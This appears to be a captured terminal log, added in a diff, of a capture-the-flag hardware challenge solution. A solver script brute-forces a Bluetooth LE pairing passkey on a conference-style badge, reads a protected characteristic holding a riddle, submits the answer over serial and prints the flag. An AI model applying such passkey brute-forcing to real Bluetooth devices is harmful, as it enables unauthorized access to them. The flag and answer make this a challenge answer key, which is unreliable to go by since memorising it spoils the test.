@@ -1,0 +1,96 @@
+$ sudo python solver.py 
+
+[*] discovering device advertising 'Silicon_Badge_6' ...
+[*] found 24:4C:AB:0F:E0:CE
+[*] discovering vendor characteristic ...
+[*] found characteristic 4bf0ff03-2a01-4c1d-9e6b-123456789abc
+[*] target 24:4C:AB:0F:E0:CE  char 4bf0ff03-2a01-4c1d-9e6b-123456789abc  (hci0)  caps in /tmp/blepk_8331zcrj
+    attempt  0: guess=     0  rounds=0  failed=True enc=False  cap_lines=518  fail
+    attempt  1: guess=     1  rounds=1  failed=True enc=False  cap_lines=620  fail
+    attempt  2: guess=     3  rounds=5  failed=True enc=False  cap_lines=669  fail
+    attempt  3: guess=    35  rounds=6  failed=True enc=False  cap_lines=628  fail
+    attempt  4: guess=    99  rounds=8  failed=True enc=False  cap_lines=766  fail
+    attempt  5: guess=   355  rounds=11  failed=True enc=False  cap_lines=889  fail
+    attempt  6: guess=  2403  rounds=14  failed=True enc=False  cap_lines=825  fail
+    attempt  7: guess= 18787  rounds=19  failed=True enc=False  cap_lines=1039  fail
+    attempt  8: guess=543075  rounds=20  failed=False enc=True  cap_lines=1175  SUCCESS
+[+] PASSKEY = 543075  (543075)
+[*] reading characteristic over the authenticated bond ...
+[!] read empty. Raw:
+[NEW] Media /org/bluez/hci0 
+	SupportedUUIDs: 0000110a-0000-1000-8000-00805f9b34fb
+	SupportedUUIDs: 0000110b-0000-1000-8000-00805f9b34fb
+Agent registered
+[Silicon_Badge_6]> scan on
+SetDiscoveryFilter success
+hci0 type 7 discovering on
+Discovery started
+[CHG] Controller D0:39:57:E9:FF:2A Discovering: yes
+[NEW] Device 2F:EA:14:8F:57:AA 2F-EA-14-8F-57-AA
+[Silicon_Badge_6]> scan off
+hci0 type 7 discovering off
+Discovery stopped
+[CHG] Device 2F:EA:14:8F:57:AA RSSI is nil
+[CHG] Controller D0:39:57:E9:FF:2A Discovering: no
+[Silicon_Badge_6]> connect 24:4C:AB:0F:E0:CE
+Attempting to connect to 24:4C:AB:0F:E0:CE
+Connection successful
+[Silicon_Badge_6]> menu gatt
+Menu gatt:
+Available commands:
+-------------------
+list-attributes [dev/local]                       List attributes
+select-attribute <attribute/UUID/local> [attribute/UUID] Select attribute
+attribute-info [attribute/UUID]                   Select attribute
+read [offset]                                     Read attribute value
+write <data=xx xx ...> [offset] [type]            Write attribute value
+acquire-write                                     Acquire Write file descriptor
+release-write                                     Release Write file descriptor
+acquire-notify                                    Acquire Notify file descriptor
+release-notify                                    Release Notify file descriptor
+notify <on/off>                                   Notify attribute value
+clone [dev/attribute/UUID]                        Clone a device or attribute
+register-application [UUID ...]                   Register profile to connect
+unregister-application                            Unregister profile
+register-service <UUID> [handle]                  Register application service.
+unregister-service <UUID/object>                  Unregister application service
+register-includes <UUID> [handle]                 Register as Included service in.
+unregister-includes <Service-UUID> <Inc-UUID>     Unregister Included service.
+register-characteristic <UUID> <Flags=read,write,notify...> [handle] Register application characteristic
+unregister-characteristic <UUID/object>           Unregister application characteristic
+register-descriptor <UUID> <Flags=read,write...> [handle] Register application descriptor
+unregister-descriptor <UUID/object>               Unregister application descriptor
+back                                              Return to main menu
+version                                           Display version
+quit                                              Quit program
+exit                                              Quit program
+help                                              Display help about this program
+export                                            Print environment variables
+script <filename>                                 Run script
+[Silicon_Badge_6]> select-attribute 4bf0ff03-2a01-4c1d-9e6b-123456789abc
+[Silicon_Badge_6:/service0028/char0029]> read
+Attempting to read /org/bluez/hci0/dev_24_4C_AB_0F_E0_CE/service0028/char0029
+[CHG] Attribute /org/bluez/hci0/dev_24_4C_AB_0F_E0_CE/service0028/char0029 Value:
+  52 69 64 64 6c 65 3a 20 49 66 20 79 6f 75 20 73  Riddle: If you s
+  70 65 6e 64 20 6d 6f 72 65 20 6f 6e 20 63 6f 66  pend more on cof
+  66 65 65 20 74 68 61 6e 20 6f 6e 20 49 54 20 73  fee than on IT s
+  65 63 75 72 69 74 79 2c 20 79 6f 75 20 77 69 6c  ecurity, you wil
+  6c 20 62 65 20 68 61 63 6b 65 64 2e 20 57 68 61  l be hacked. Wha
+  74 e2 80 99 73 20 6d 6f 72 65 2c 20 79 6f 75 20  t...s more, you 
+  64 65 73 65 72 76 65 20 74 6f 20 62 65 20 68 61  deserve to be ha
+  63 6b 65 64 2e                                   cked.           
+  52 69 64 64 6c 65 3a 20 49 66 20 79 6f 75 20 73  Riddle: If you s
+  70 65 6e 64 20 6d 6f 72 65 20 6f 6e 20 63 6f 66  pend more on cof
+  66 65 65 20 74 68 61 6e 20 6f 6e 20 49 54 20 73  fee than on IT s
+  65 63 75 72 69 74 79 2c 20 79 6f 75 20 77 69 6c  ecurity, you wil
+  6c 20 62 65 20 68 61 63 6b 65 64 2e 20 57 68 61  l be hacked. Wha
+  74 e2 80 99 73 20 6d 6f 72 65 2c 20 79 6f 75 20  t...s more, you 
+  64 65 73 65 72 76 65 20 74 6f 20 62 65 20 68 61  deserve to be ha
+  63 6b 65 64 2e                                   cked.           
+[Silicon_Badge_6:/service0028/char0029]> 
+
+[+] passkey = 543075
+[+] riddle  = None
+[*] submitting 'Richard Clarke' on /dev/ttyUSB0 @ 115200
+
+[+][+][+] FLAG: esc_2026{silicon_badge_e3e77acd}
